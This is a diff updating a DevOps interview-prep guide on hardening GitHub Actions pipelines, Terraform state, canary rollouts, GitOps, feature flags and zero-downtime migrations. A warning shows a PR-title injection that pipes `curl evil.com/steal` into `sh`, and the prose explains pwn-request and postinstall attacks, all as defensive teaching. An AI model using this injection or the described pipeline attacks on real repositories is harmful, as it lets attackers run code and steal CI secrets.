+4. **Pin third-party Actions by full commit SHA**: a tag like `@v4` can be moved to other code by anyone who takes over the maintainer's account; a commit SHA cannot. This is not theory: in March 2026 attackers moved almost all version tags of the popular `trivy-action`, and every pipeline that used a tag ran a program that stole its secrets. Dependabot updates SHA pins and the version comment for you.
+
+> **Diagram:** `oidc-exchange` — How a workflow gets cloud access without a stored key. Job → GitHub: "who am I?" → signed token (repo, branch) → cloud checks signature and trust policy → short-lived credentials → push image. The cloud stores only a trust rule, GitHub stores no key.
 
 > **Analogy** 🪪
 >
 > **Picture it — a visitor badge that expires at 5 PM vs a master key copied on a desk**
 >
-> Static AWS keys in CI secrets are a master key that works forever if leaked. OIDC is a visitor badge minted for one specific workflow run on `main` that automatically turns into a pumpkin 15 minutes later.
+> Static AWS keys in CI secrets are a master key that works forever if leaked. OIDC is a visitor badge printed for one specific workflow run on `main` that stops working at the end of the hour.
 
 > **Interactive animation:** `ci-pipeline` — rendered by the page script in the HTML version.
 
@@ -2350,10 +3710,12 @@ jobs:
     runs-on: ubuntu-latest
     strategy:
       matrix:
-        python-version: ["3.11", "3.12"]
+        python-version: ["3.13", "3.14"]
     steps:
-      - uses: actions/checkout@v4
-      - uses: actions/setup-python@v5
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1        # v7.0.1
+        with:
+          persist-credentials: false
+      - uses: actions/setup-python@6d4fd22b20465ccc0f7354476588e8df7c9ca0e0    # v7.1.0
         with:
           python-version: ${{ matrix.python-version }}
           cache: pip
@@ -2363,13 +3725,38 @@ jobs:
     if: github.ref == 'refs/heads/main'
     needs: test
     runs-on: ubuntu-latest
+    outputs:
+      digest: ${{ steps.build.outputs.digest }}
     permissions:
       contents: read
       packages: write
-      id-token: write        # Needed for keyless OIDC + Cosign signing
+      id-token: write        # Needed for OIDC: cloud login and keyless signing
+      attestations: write
     steps:
-      - uses: actions/checkout@v4
-      - run: echo "Build, push digest, and sign with OIDC"
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1        # v7.0.1
+        with:
+          persist-credentials: false
+      - uses: docker/setup-buildx-action@f87e5991a6d7451dcb8d9637bfbc97413f497069   # v4.4.1
+      - uses: docker/login-action@8aa5831fb8d48d8f76594c7ddde61ae58019f550          # v4.8.0
+        with:
+          registry: ghcr.io
+          username: ${{ github.actor }}
+          password: ${{ secrets.GITHUB_TOKEN }}
+      - id: build
+        uses: docker/build-push-action@c3c9e263c25d99ce0380d002d59b67737d91b0dc     # v7.4.0
+        with:
+          push: true
+          tags: ghcr.io/acme/orders:${{ github.sha }}
+          cache-from: type=gha
+          cache-to: type=gha,mode=max
+      - uses: actions/attest-build-provenance@4d101475d8b20a2381f78447822ac1eab6504dd8   # v4.2.2
+        with:
+          subject-name: ghcr.io/acme/orders
+          subject-digest: ${{ steps.build.outputs.digest }}
+          push-to-registry: true
+      - env:
+          DIGEST: ${{ steps.build.outputs.digest }}
+        run: echo "Deploy ghcr.io/acme/orders@${DIGEST}" >> "$GITHUB_STEP_SUMMARY"
 ```
 
 ```bash
@@ -2385,11 +3772,24 @@ actionlint .github/workflows/ci.yml
 >
 > **Never write `run: echo "${{ github.event.pull_request.title }}"`.** A PR titled `"; curl evil.com/steal | sh #` executes in your runner! Pass it via `env: PR_TITLE: ${{ github.event.pull_request.title }}` and quote `"$PR_TITLE"` in bash.
 
+### What attackers do with a pipeline
+
+A CI job is worth more to an attacker than a server: it has the publish token, cloud access, and it runs whatever the repository says. Know these four ways in:
+
+1. **Pwn request**: a workflow with `on: pull_request_target` runs with secrets and a token that can write. If it checks out and *runs* the code of the pull request, any stranger can execute commands with your secrets. Since version 7, `actions/checkout` refuses to fetch fork code in such a workflow, and GitHub blocks the event by default in public repositories. Old workflows and hand-written `git fetch` lines are still dangerous.
+2. **Script injection**: `${{ … }}` is replaced *before* the shell starts. A branch name, issue title or PR title in a `run:` block becomes part of the script (see the warning below).
+3. **Moved tag**: see point 4 above. Actions also use other actions. A workflow **lockfile** (`gh actions-lock`, new in late 2026) records the commit of every action, including these indirect ones, and is easier to maintain than SHA pins by hand.
+4. **Poisoned cache**: a job with low rights writes a manipulated dependency cache, and the release job restores it. Do not restore caches in the job that builds the release, or build the cache key so that only `main` can write it.
+
+A cheap check for all of this is a linter: `actionlint` finds syntax and quoting errors, `zizmor` finds the security problems above.
+
 **Interview question**
 
 *Why does `concurrency.cancel-in-progress` set to `true` on `pull_request` make sense, while setting it to `true` on `main` deployments is dangerous?*
 
 On a pull request, pushing a new commit makes the previous test run obsolete, so cancelling it saves CI minutes and speeds up feedback. On `main`, cancelling an in-progress `terraform apply` or Kubernetes deploy mid-flight can leave state locks held or rollouts half-finished. On `main`, queue runs (`cancel-in-progress: false`) instead.
+
+One more detail: by default only *one* run can wait in a group. If a third commit arrives while the first is deploying, the waiting second run is cancelled and replaced. For deploys of `main` this is usually fine, because the newest commit contains the older ones. When every run must happen (for example one migration per commit), set `queue: max`, which lets up to 100 runs wait in order.
 
 **Answer — safe vs unsafe workflow expression handling**
 
@@ -2398,6 +3798,60 @@ On a pull request, pushing a new commit makes the previous test run obsolete, so
 PR_TITLE='Fix bug $(whoami)'
 printf 'PR title: %s\n' "$PR_TITLE"
 # PR title: Fix bug $(whoami)
+```
+
+**Interview question**
+
+*Review this workflow of a public repository. It "only runs the tests and comments the result". Find the security problems and rewrite it.*
+
+```yaml
+name: PR tests
+on: pull_request_target
+jobs:
+  test:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          ref: ${{ github.event.pull_request.head.sha }}
+      - run: npm install && npm test
+      - run: echo "Tests passed for ${{ github.event.pull_request.title }}"
+      - uses: some-user/comment-action@main
+        with:
+          token: ${{ secrets.BOT_TOKEN }}
+```
+
+1. **Stranger's code with your secrets**: `pull_request_target` plus a checkout of the PR head plus `npm install`. The attacker only adds a `postinstall` script to `package.json`. This alone gives away everything.
+2. **No `permissions:` block**, so the token may have write access to the repository.
+3. **Script injection** through the PR title in `run:`.
+4. **A third-party action on a branch** (`@main`) that receives a token. Its owner, or whoever steals the account, can change the code at any time.
+5. **`npm install` instead of `npm ci`**, so the tests do not even run with the locked versions.
+
+**The rewrite** uses the harmless `pull_request` event: read-only token, no secrets, and the result is visible as a check without any comment. If you really need a comment, do it in a second workflow (`workflow_run`) that never runs code from the pull request.
+
+**Answer — the safe version**
+
+```yaml
+name: PR tests
+on: pull_request
+permissions:
+  contents: read
+jobs:
+  test:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1      # v7.0.1
+        with:
+          persist-credentials: false
+      - uses: actions/setup-node@8fccf151e3ba8038c300f83b40c8fd1e94f9c5ce    # v7.2.0
+        with:
+          node-version: 26
+          cache: npm
+      - run: npm ci && npm test
+      - env:
+          PR_TITLE: ${{ github.event.pull_request.title }}
+        run: printf 'Tests passed for %s\n' "$PR_TITLE"
 ```
 
 <a id="31-iac-terraform"></a>
@@ -2410,7 +3864,7 @@ printf 'PR title: %s\n' "$PR_TITLE"
 
 Just as Kubernetes reconciles Pods from YAML, **Infrastructure as Code (IaC)** tools like **Terraform** (or OpenTofu) reconcile cloud resources — RDS databases, S3 buckets, SQS queues, IAM roles — from version-controlled `.tf` files.
 
-Terraform works by comparing three things: your `.tf` **configuration** (desired state), the **state file** (`terraform.tfstate`, stored remotely in encrypted S3/GCS with state locking so two engineers never apply simultaneously), and **real cloud APIs**. Running `terraform plan` computes an exact diff (`+ create`, `~ update in-place`, `-/+ destroy and replace`) before touching a single resource.
+Terraform works by comparing three things: your `.tf` **configuration** (desired state), the **state file** (Terraform's notebook: which real resource belongs to which block; stored remotely, encrypted, and with a lock so two engineers never apply at the same time), and **real cloud APIs**. Running `terraform plan` computes an exact diff (`+ create`, `~ update in-place`, `-/+ destroy and replace`) before touching a single resource.
 
 > **Analogy** 📐
 >
@@ -2421,7 +3875,7 @@ Terraform works by comparing three things: your `.tf` **configuration** (desired
 > **Interactive animation:** `iac-plan` — rendered by the page script in the HTML version.
 
 ```hcl
-# main.tf — declare an encrypted, versioned S3 bucket for app uploads
+# main.tf — a versioned S3 bucket for app uploads (S3 encrypts new objects by default)
 resource "aws_s3_bucket" "uploads" {
   bucket = "acme-orders-uploads-${var.env}"
 
@@ -2452,11 +3906,36 @@ terraform plan -out=tfplan
 
 > **Warning**
 >
-> **Always read `terraform plan` output for `-/+` (destroy and replace) before approving.** Changing an immutable attribute on an `aws_db_instance` (like `identifier` or `availability_zone`) will **drop your production database** unless guarded by `prevent_destroy = true` and careful review!
+> **Always read `terraform plan` output for `-/+` (destroy and replace) before approving.** Changing an attribute that cannot be changed in place on an `aws_db_instance` (like `storage_encrypted`, `username` or `availability_zone`) will **delete your production database and create an empty one**. Two guards: `prevent_destroy = true` stops the plan, but only while the block is still in the code. `deletion_protection = true` is a setting in AWS itself and also stops you when somebody removes the block.
+
+### Remote state, and changing code without destroying things
+
+```hcl
+terraform {
+  required_version = ">= 1.11"
+
+  backend "s3" {
+    bucket       = "acme-tfstate"
+    key          = "orders/prod/terraform.tfstate"
+    region       = "eu-west-1"
+    encrypt      = true
+    use_lockfile = true
+  }
+}
+```
+
+1. **Locking**: `use_lockfile = true` writes a small lock object next to the state in S3. The old way with a DynamoDB table still works but is deprecated.
+2. **One state per environment and system.** A mistake in one state cannot touch the others, and plans stay fast.
+3. **`moved`** says "this resource has a new name in the code". Without it, a rename means destroy and create.
+4. **`import`** takes an existing resource into the state, for example one that somebody made in the console.
+5. **`removed`** (with `destroy = false`) makes Terraform forget a resource without deleting it.
+6. **Secrets**: everything in the state is readable text. Use *write-only* arguments and *ephemeral* values (Terraform 1.10 and 1.11), which are never stored, or let AWS manage the database password itself.
+
+**Terraform or OpenTofu?** In 2023 Terraform changed to a licence that is no longer open source, and the community continued the last open version as OpenTofu. For daily work both are nearly the same (`tofu plan`, `tofu apply`). OpenTofu adds encryption of the state file itself; Terraform adds features for HashiCorp's own platform. Do not switch back and forth between them on the same state.
 
 **Interview question**
 
-*Why must `terraform.tfstate` be stored in a remote backend with locking (e.g., S3 + native lockfile/DynamoDB) rather than committed to Git?*
+*Why must `terraform.tfstate` be stored in a remote backend with locking (for example S3 with `use_lockfile`) rather than committed to Git?*
 
 Two reasons: **security** (the state file stores sensitive attributes like database passwords and private keys in plaintext JSON) and **concurrency** (if two developers run `terraform apply` at the same time from local state files, they create duplicate resources and corrupt state). Remote state encrypts at rest and acquires an exclusive lock during every `apply`.
 
@@ -2475,13 +3954,45 @@ for sym, res, note in plan_actions:
 # -/+  aws_db_instance.primary      # DANGER: destroy and recreate
 ```
 
+**Interview question**
+
+*You clean up the code and rename `aws_s3_bucket.uploads` to `aws_s3_bucket.order_files`. You changed only the name in the code, not the bucket. The plan says `1 to add, 0 to change, 1 to destroy`. Why, and how do you get to zero changes?*
+
+1. **The state maps addresses to real things.** It says "`aws_s3_bucket.uploads` is the bucket acme-orders-uploads-prod". The new code has an address that the state does not know (create) and no longer has the old one (destroy).
+2. **What an apply would do**: try to delete a bucket full of customer files. With `prevent_destroy` it fails; without it, only the fact that S3 refuses to delete non-empty buckets saves you. A database has no such luck.
+3. **Fix**: a `moved` block. It is reviewed in the same pull request and works for every colleague and every environment, unlike the manual `terraform state mv`.
+4. **When to delete the block**: after all environments have applied it once.
+
+**Answer — the plan before and after the `moved` block**
+
+```hcl
+moved {
+  from = aws_s3_bucket.uploads
+  to   = aws_s3_bucket.order_files
+}
+```
+
+**Answer — what the plan prints**
+
+```bash
+terraform plan        # without the moved block
+#   # aws_s3_bucket.order_files will be created
+#   # aws_s3_bucket.uploads will be destroyed
+#   # (because aws_s3_bucket.uploads is not in configuration)
+# Plan: 1 to add, 0 to change, 1 to destroy.
+
+terraform plan        # with the moved block
+#   # aws_s3_bucket.uploads has moved to aws_s3_bucket.order_files
+# Plan: 0 to add, 0 to change, 0 to destroy.
+```
+
 <a id="32-deploy-strategies"></a>
 
 ## 32. Deployment Strategies: Rolling, Blue-Green & Canary
 
 - **Rolling** `gradual pod swap, 2 versions live` <!-- good -->
 - **Blue-Green** `instant switch, 2x peak capacity` <!-- good -->
-- **Canary** `1% → 10% → 50% → 100% gated by metrics` <!-- great -->
+- **Canary** `5% → 25% → 100% gated by metrics` <!-- great -->
 
 Every deployment strategy answers one question: *if this release has a bug that unit tests missed, how many users feel it and how fast can we undo it?*
 
@@ -2498,27 +4009,60 @@ Every deployment strategy answers one question: *if this release has a bug that 
 > **Interactive animation:** `deploy-strategies` — rendered by the page script in the HTML version.
 
 ```yaml
-# Argo Rollouts canary spec — automatic progressive shift with pause gates
+# Argo Rollouts canary — the traffic share is set in the HTTPRoute, the metrics decide
 apiVersion: argoproj.io/v1alpha1
 kind: Rollout
 metadata:
   name: checkout-api
 spec:
   replicas: 10
+  workloadRef:                       # reuse the Pod template of your existing Deployment
+    apiVersion: apps/v1
+    kind: Deployment
+    name: checkout-api
+    scaleDown: onsuccess
   strategy:
     canary:
+      stableService: checkout-stable
+      canaryService: checkout-canary
+      trafficRouting:
+        plugins:
+          argoproj-labs/gatewayAPI:
+            httpRoute: checkout      # the plugin changes the weights in this route
+            namespace: prod
+      analysis:                      # runs in the background during all steps
+        templates:
+          - templateName: canary-error-rate
+        startingStep: 1
       steps:
         - setWeight: 5
         - pause: { duration: 5m }
         - setWeight: 25
         - pause: { duration: 10m }
-        - setWeight: 100
+---
+apiVersion: argoproj.io/v1alpha1
+kind: AnalysisTemplate
+metadata:
+  name: canary-error-rate
+spec:
+  metrics:
+    - name: error-rate
+      interval: 1m
+      failureLimit: 2                # the third bad measurement aborts the rollout
+      successCondition: result[0] < 0.01
+      provider:
+        prometheus:
+          address: http://prometheus.monitoring:9090
+          query: |
+            sum(rate(http_requests_total{service="checkout-canary", status=~"5.."}[2m]))
+              / sum(rate(http_requests_total{service="checkout-canary"}[2m]))
 ```
 
 ```bash
-# Promote or abort a live canary rollout
-kubectl argo rollouts status checkout-api
-# Healthy (canary weight: 5% | error rate: 0.02% < threshold 0.5%)
+# Watch the rollout, or decide by hand
+kubectl argo rollouts get rollout checkout-api --watch
+kubectl argo rollouts promote checkout-api     # skip the current pause
+kubectl argo rollouts abort checkout-api       # send all traffic back to the stable version
 ```
 
 - **Strength — caps blast radius to 1–5% of traffic** Even a subtle production-only bug fails automatically at 5% instead of taking down 100% of users.
@@ -2536,6 +4080,21 @@ Pick **Canary** (`5% → 25% → 100%`) with automated metric analysis comparing
 
 **Answer — automated canary gate decision in Python**
 
+```javascript
+const gate = (stable, canary, { minRequests = 500 } = {}) => {
+  if (canary.requests < minRequests) return "WAIT: not enough traffic to decide";
+  const errors = (x) => x.errors / x.requests;
+  if (errors(canary) > Math.max(errors(stable) * 2, 0.001)) return "ABORT: error rate";
+  if (canary.p99 > stable.p99 * 1.25) return "ABORT: latency";
+  return "PROMOTE";
+};
+const stable = { requests: 95000, errors: 190, p99: 140 };                      // 0.2% errors
+console.log(gate(stable, { requests: 5000, errors: 90, p99: 155 }));            // ABORT: error rate
+console.log(gate(stable, { requests: 5000, errors: 9, p99: 210 }));             // ABORT: latency
+console.log(gate(stable, { requests: 40, errors: 0, p99: 130 }));               // WAIT: not enough traffic to decide
+console.log(gate(stable, { requests: 5000, errors: 12, p99: 150 }));            // PROMOTE
+```
+
 ```python
 baseline = {"error_rate": 0.002, "p99_ms": 140}
 canary   = {"error_rate": 0.018, "p99_ms": 155}
@@ -2543,6 +4102,29 @@ canary   = {"error_rate": 0.018, "p99_ms": 155}
 promote = canary["error_rate"] <= baseline["error_rate"] * 2 and canary["p99_ms"] <= baseline["p99_ms"] * 1.25
 print("Canary decision:", "PROMOTE" if promote else "ABORT & ROLLBACK")
 # Canary decision: ABORT & ROLLBACK
+```
+
+**Interview question**
+
+*A team runs a canary with Argo Rollouts: 10 replicas, first step `setWeight: 5`, no traffic router configured. The dashboard shows that the canary gets about 10% of the requests, not 5%. Two days later they roll out a service with 3 replicas, and the first step hits a third of all users. Is this a bug?*
+
+1. **No. Without a traffic router the only tool is the number of Pods.** The Service spreads requests evenly over all Ready Pods, so the share of the canary is the share of its Pods.
+2. **Pods are whole numbers**: 5% of 10 Pods is 0.5, rounded up to 1 canary Pod beside 9 stable ones: 10%. With 3 replicas, 1 canary beside 2 stable Pods is 33%.
+3. **The smallest possible step** without a router is one Pod. For a 1% step you would need about 100 Pods.
+4. **Fix**: let something in the request path do the split: a Gateway API route with weights, a service mesh, or a cloud load balancer. The weight then no longer depends on the number of Pods.
+5. **Also note**: a weight on *requests* means one user can meet both versions within a minute. If this is a problem (different UI, different data format), split by a header or cookie, or use a feature flag (§34).
+
+**Answer — the real share of a canary without a router**
+
+```javascript
+// Argo Rollouts without a router: canary = ceil(replicas * weight), the rest stays stable
+const share = (replicas, weightPct) => {
+  const canary = Math.ceil((replicas * weightPct) / 100);
+  return `${canary} canary + ${replicas - canary} stable: ${Math.round((canary / replicas) * 100)}%`;
+};
+console.log(share(10, 5));    // 1 canary + 9 stable: 10%
+console.log(share(3, 5));     // 1 canary + 2 stable: 33%
+console.log(share(100, 1));   // 1 canary + 99 stable: 1%
 ```
 
 <a id="33-gitops"></a>
@@ -2553,15 +4135,15 @@ print("Canary decision:", "PROMOTE" if promote else "ABORT & ROLLBACK")
 - **Pull GitOps** `Argo CD / Flux inside cluster reconciles Git` <!-- great -->
 - **Rollback** `git revert` <!-- great -->
 
-In traditional push-based CD, your CI runner (GitHub Actions) holds cluster-admin credentials and runs `kubectl apply` at the end of a workflow. If someone later runs `kubectl edit` manually, CI has no idea production drifted until the next deploy.
+In traditional push-based CD, your CI runner (GitHub Actions) holds credentials for the production cluster, often far too powerful ones, and runs `kubectl apply` at the end of a workflow. If someone later runs `kubectl edit` manually, CI has no idea production drifted until the next deploy.
 
-**GitOps** flips the direction: an agent running *inside* the cluster (**Argo CD** or **Flux**) continuously watches a Git repository containing your Kubernetes manifests (`overlays/prod/`). To deploy v1.4.3, CI opens (or commits) a 1-line image digest bump in the GitOps repo. Argo CD detects the commit, pulls it, applies the diff, and continuously heals any manual drift. Every production change has a Git author, PR review, and audit trail — and rolling back is literally `git revert`.
+**GitOps** flips the direction: an agent running *inside* the cluster (**Argo CD** or **Flux**) continuously watches a Git repository containing your Kubernetes manifests (`overlays/prod/`). To deploy v1.4.3, CI opens (or commits) a 1-line image digest bump in the GitOps repo. Argo CD detects the commit (it asks Git every two to three minutes, or at once with a webhook), applies the diff, and can undo manual changes. Every production change has a Git author, PR review, and audit trail — and rolling back is literally `git revert`.
 
 > **Analogy** 📡
 >
 > **Picture it — subscribing to a published menu vs letting delivery drivers into the kitchen**
 >
-> Push CD hands external CI runners keys to your production kitchen. GitOps locks the kitchen door and has the head chef (Argo CD) check the official Git menu board every minute, updating the kitchen to match whatever was approved on the board.
+> Push CD hands external CI runners keys to your production kitchen. GitOps locks the kitchen door and has the head chef (Argo CD) check the official Git menu board every few minutes, updating the kitchen to match whatever was approved on the board.
 
 > **Interactive animation:** `gitops` — rendered by the page script in the HTML version.
 
@@ -2601,6 +4183,14 @@ argocd app get orders-prod --refresh | grep -E "Sync Status|Health Status"
 >
 > **Separate your application source repo (or CI branch) from your rendered deployment manifests (or use a dedicated `deploy/` path) so CI updating an image tag does not trigger an infinite CI build loop.**
 
+### Order inside a sync, and many applications
+
+1. **Sync waves** put resources in order. The annotation `argocd.argoproj.io/sync-wave: "-1"` runs before wave `0` (the default). Argo CD waits until everything in one wave is healthy before it starts the next.
+2. **Hooks** run a Job at a fixed point: `argocd.argoproj.io/hook: PreSync` is the usual place for the "expand" database migration (§35). If the Job fails, the new version is not deployed.
+3. **ApplicationSet** creates one Application per environment, cluster, or folder from a template. This replaces copying Application files.
+4. **Promotion is a Git change**: staging and production are folders. "Promote" means a pull request that copies the digest from `overlays/staging` to `overlays/prod`. Tools like Kargo automate exactly this step.
+5. **Secrets do not go into this repository in readable form.** Commit an `ExternalSecret` (§36), or an encrypted file (SOPS, Sealed Secrets).
+
 **Interview question**
 
 *What happens when an engineer runs `kubectl scale deployment/orders-api --replicas=10` during an incident on a cluster managed by Argo CD with `selfHeal: true`?*
@@ -2609,6 +4199,18 @@ Within seconds, Argo CD detects that live cluster state (`replicas: 10`) differs
 
 **Answer — simulate GitOps drift detection**
 
+```javascript
+const git = { image: "orders@sha256:aaa", replicas: 6 };
+const live = { image: "orders@sha256:aaa", replicas: 10 };
+
+const drift = (desired, actual, ignore = []) =>
+  Object.keys(desired).filter((k) => !ignore.includes(k) && desired[k] !== actual[k])
+    .map((k) => `${k}: ${actual[k]} -> ${desired[k]}`);
+
+console.log(drift(git, live));                 // [ 'replicas: 10 -> 6' ]
+console.log(drift(git, live, ["replicas"]));   // []      what "ignoreDifferences" does for an HPA
+```
+
 ```python
 git_desired = {"image": "orders@sha256:aaa", "replicas": 6}
 cluster_live = {"image": "orders@sha256:aaa", "replicas": 10}
@@ -2616,6 +4218,31 @@ cluster_live = {"image": "orders@sha256:aaa", "replicas": 10}
 drift = {k: (cluster_live[k], git_desired[k]) for k in git_desired if cluster_live[k] != git_desired[k]}
 print("Detected drift (live -> desired):", drift)
 # Detected drift (live -> desired): {'replicas': (10, 6)}
+```
+
+**Interview question**
+
+*You add an HPA to a service that Argo CD manages with `selfHeal: true`. The manifest in Git still says `replicas: 3`. During the next traffic peak the number of Pods jumps between 3 and 9 every few seconds, and errors rise. Explain it and fix it.*
+
+1. **Two controllers own one field.** The HPA sets `replicas: 9` because CPU is high. Argo CD sees a difference to Git, where it says 3, and sets it back within seconds. The HPA reacts again, and so on.
+2. **Each of them works correctly.** The mistake is the configuration: a field in the desired state must have exactly one owner.
+3. **Fix**: delete the `replicas` line from the manifest in Git. Then Argo CD has no opinion about it, and the HPA is the only owner.
+4. **If the line comes from a chart you cannot change**: tell Argo CD to ignore the field with `ignoreDifferences`, together with the sync option `RespectIgnoreDifferences=true`, so that it is also ignored when a sync is applied.
+5. **The same pattern appears elsewhere**: a VPA that changes requests, a service mesh that injects a sidecar, a certificate manager that fills in a CA bundle.
+
+**Answer — ignore the field when you cannot remove it**
+
+```yaml
+# In the Argo CD Application, under spec:
+spec:
+  ignoreDifferences:
+    - group: apps
+      kind: Deployment
+      jsonPointers:
+        - /spec/replicas
+  syncPolicy:
+    syncOptions:
+      - RespectIgnoreDifferences=true
 ```
 
 <a id="34-feature-flags"></a>
@@ -2637,6 +4264,25 @@ A **feature flag** decouples them: you merge dark code behind `if flags.enabled(
 > Electricians install outlets and light fixtures weeks before a building opens (deploy). On opening day, the manager walks over and flips the dimmer switch from 0% to 100% (release).
 
 > **Interactive animation:** `feature-flag` — rendered by the page script in the HTML version.
+
+**Code — a sticky percentage rollout**
+
+```javascript
+import { createHash } from "node:crypto";
+
+// The same user always lands in the same bucket 0..99, on every Pod and in every language
+const bucket = (flag, userId) =>
+  parseInt(createHash("sha256").update(`${flag}:${userId}`).digest("hex").slice(0, 8), 16) % 100;
+const isEnabled = (flag, userId, rolloutPct) => bucket(flag, userId) < rolloutPct;
+
+for (const id of ["user_101", "user_102", "user_103", "user_104"]) {
+  console.log(id, "-> enabled at 25%:", isEnabled("new-checkout", id, 25));
+}
+// user_101 -> enabled at 25%: false
+// user_102 -> enabled at 25%: false
+// user_103 -> enabled at 25%: true
+// user_104 -> enabled at 25%: false
+```
 
 ```python
 import hashlib
@@ -2661,6 +4307,17 @@ for uid in ("user_101", "user_102", "user_103", "user_104"):
 >
 > **Never evaluate a feature flag via a synchronous remote HTTP call on every request.** Use an SDK that caches rules in memory and streams updates asynchronously — if the flag service goes down, your app must fall back cleanly to safe defaults (`False`).
 
+### Four kinds of flags, four lifetimes
+
+Not every flag is temporary. Write the kind down when you create the flag, because it decides who may change it and when it must go:
+
+1. **Release flag** — hides unfinished work. Lives days to weeks. Changed by the team. Delete it two weeks after it reached 100%.
+2. **Experiment flag** — A/B test. Lives until the result is significant. Changed by product people. The bucket must stay fixed during the test.
+3. **Operations flag (kill switch)** — turns off an expensive or fragile feature. Lives for years, on purpose. Test it regularly, otherwise it will not work on the day you need it.
+4. **Permission flag** — "customer X has the premium export". This is business data and lives forever. It belongs in your product database with a real access model, not in the flag tool.
+
+To avoid being tied to one vendor, use the **OpenFeature** SDK in your code. It is a common API for flags (a CNCF project), and the vendor is a plug-in behind it.
+
 **Interview question**
 
 *Why must percentage rollouts hash `(flag_name + user_id)` rather than calling `random.random() < 0.10`?*
@@ -2682,6 +4339,32 @@ print("10% subset of 50%:", at_10.issubset(at_50), "| counts:", len(at_10), len(
 # 10% subset of 50%: True | counts: 9 44
 ```
 
+**Interview question**
+
+*At 14:00:00 an operator turns the kill switch off for a broken feature. Errors do not stop immediately: they fall in steps and end at 14:01:00. Each step is a group of Pods. The flag tool promises "changes in milliseconds". Where does the minute come from, and is it acceptable?*
+
+1. **The SDK in each Pod keeps the rules in memory.** Evaluation must be local, because a network call per request would be slow and would make the flag service a single point of failure.
+2. **This SDK polls** every 60 seconds. Each Pod started at another moment, so each has its own rhythm: a new group of Pods learns the change every few seconds, and the slowest one after a full minute.
+3. **Streaming** is what the vendor means by milliseconds: the SDK holds an open connection and gets a push. Often a proxy or firewall closes that connection, and the SDK silently falls back to polling. Check the SDK's log.
+4. **Is it acceptable?** For a release flag, yes. For a kill switch that protects payments, no: use streaming, poll every few seconds as fallback, and export the *age of the rules* as a metric, so you can see Pods with old rules.
+5. **Do not forget caches**: if the feature's output is cached in a CDN or in Redis, the old result lives on until it expires, whatever the flag says.
+
+**Answer — when do the Pods learn about the change?**
+
+```javascript
+const POLL = 60;
+const podStartOffsets = [2, 11, 19, 33, 47, 58];           // second in each minute when a Pod polls
+const learnedAfter = podStartOffsets.map((s) => s % POLL).sort((a, b) => a - b);
+
+const stillBroken = (t) => learnedAfter.filter((s) => s > t).length / learnedAfter.length;
+for (const t of [0, 15, 30, 45, 60]) console.log(`${t}s: ${Math.round(stillBroken(t) * 100)}% of Pods still use the old value`);
+// 0s: 100% of Pods still use the old value
+// 15s: 67% of Pods still use the old value
+// 30s: 50% of Pods still use the old value
+// 45s: 33% of Pods still use the old value
+// 60s: 0% of Pods still use the old value
+```
+
 <a id="35-zero-downtime-migrations"></a>
 
 ## 35. Zero-Downtime Database Migrations
@@ -2692,11 +4375,17 @@ print("10% subset of 50%:", at_10.issubset(at_50), "| counts:", len(at_10), len(
 
 During a rolling update, **old code (v1) and new code (v2) talk to the exact same database at the same time**. If you rename or drop a column in a single migration (`ALTER TABLE users RENAME COLUMN name TO full_name`), every running v1 Pod immediately crashes with `column "name" does not exist` — and rolling back to v1 fails too!
 
-The **Expand-and-Contract** pattern makes every schema change 100% zero-downtime and rollback-safe across three separate deploys:
+The **Expand-and-Contract** pattern splits the change into small steps. Every step works together with the code before it *and* after it, so you can stop or go back at any point:
 
-1. **Expand**: Add the new nullable column (`full_name`) while keeping `name`. Deploy code that **dual-writes** both `name` and `full_name`, and reads `COALESCE(full_name, name)`.
-2. **Backfill**: Run a throttled background Job in small batches (1,000 rows at a time, never one giant table-locking `UPDATE`) to copy historical `name` → `full_name`, then add `NOT NULL` using `NOT VALID` + `VALIDATE CONSTRAINT`.
-3. **Contract**: Deploy code that only reads/writes `full_name`. Once v1 is completely gone and rollback window has passed, drop the old `name` column in a final cleanup migration.
+1. **Expand**: Add the new nullable column `full_name`. Nobody uses it yet.
+2. **Write both, read old**: Deploy code that writes `name` *and* `full_name`, but still **reads `name`**. Wait until no old Pod is running.
+3. **Backfill**: A throttled background job copies `name` → `full_name` for the old rows, in small batches (1,000 rows at a time). One giant `UPDATE` would hold locks on all rows until it ends and fill the disk with old row versions. Then check that both columns are equal, and make `full_name` `NOT NULL` with `NOT VALID` first and `VALIDATE CONSTRAINT` second.
+4. **Read new**: Deploy code that reads `full_name` and still writes both. If something is wrong, roll back: `name` is up to date.
+5. **Contract**: Remove the `NOT NULL` from `name`, deploy code that uses only `full_name`, and drop `name` when you are sure that you will not roll back any more.
+
+> **Diagram:** `expand-contract` — Five steps, and at every step both running versions work. Rows: 1 expand, 2 write both / read old, 3 backfill, 4 read new, 5 contract. Columns: `name`, `full_name`, old Pods, new Pods.
+
+A tempting shortcut is to read `COALESCE(full_name, name)` already in step 2. Do not do it: old Pods still update only `name`, and then the new Pods show the outdated `full_name`. The second question below shows this bug.
 
 > **Analogy** 🌉
 >
@@ -2712,35 +4401,65 @@ The **Expand-and-Contract** pattern makes every schema change 100% zero-downtime
 # CREATE INDEX idx_orders_user_id ON orders (user_id);
 
 # GOOD: builds index online without blocking writes (must run outside transaction)
-psql "$DATABASE_URL" -c "CREATE INDEX CONCURRENTLY IF NOT EXISTS idx_orders_user_id ON orders (user_id);"
+psql "$DATABASE_URL" -c "CREATE INDEX CONCURRENTLY idx_orders_user_id ON orders (user_id);"
 # CREATE INDEX
+
+# If it is interrupted, a broken index with this name stays behind. "IF NOT EXISTS" would then
+# say "already exists, skipping" and report success. Always look for invalid indexes:
+psql "$DATABASE_URL" -c "SELECT indexrelid::regclass AS index FROM pg_index WHERE NOT indisvalid;"
+#        index
+# --------------------
+#  idx_orders_user_id          -> DROP INDEX CONCURRENTLY idx_orders_user_id; and build it again
 ```
 
 ```python
-# Step 1 (Expand): dual-write helper so v1 and v2 stay 100% compatible
+# Step 2: write both columns, so old and new code always see the same value
 def save_user_expand(row, new_name):
-    row["name"] = new_name        # keeps v1 readers happy
-    row["full_name"] = new_name   # populates v2 column
+    row["name"] = new_name        # old code reads this
+    row["full_name"] = new_name   # the new column is filled along the way
     return row
 
 user = save_user_expand({"id": 7}, "Ada Lovelace")
 print(user)   # {'id': 7, 'name': 'Ada Lovelace', 'full_name': 'Ada Lovelace'}
 ```
 
